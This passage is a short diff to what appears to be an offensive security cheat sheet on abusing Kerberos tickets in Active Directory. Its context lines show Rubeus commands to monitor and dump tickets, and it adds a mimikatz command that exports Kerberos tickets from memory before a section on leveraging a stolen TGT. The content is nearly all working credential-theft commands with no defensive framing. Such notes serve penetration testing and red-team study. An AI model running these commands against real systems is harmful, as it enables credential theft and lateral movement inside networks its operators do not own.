@@ -47,6 +47,13 @@ Rubeus monitor /interval:<interval> /targetuser:<user>
 ```
 Rubeus.exe dump /luid:<luid> /nowrap
 ```
+* Use mimikatz
+
+```
+mimikatz !sekurlsa::tickets /export
+```
+
+
 # Leverage the TGT
 
 * Use Rubeus to leverage the TGT
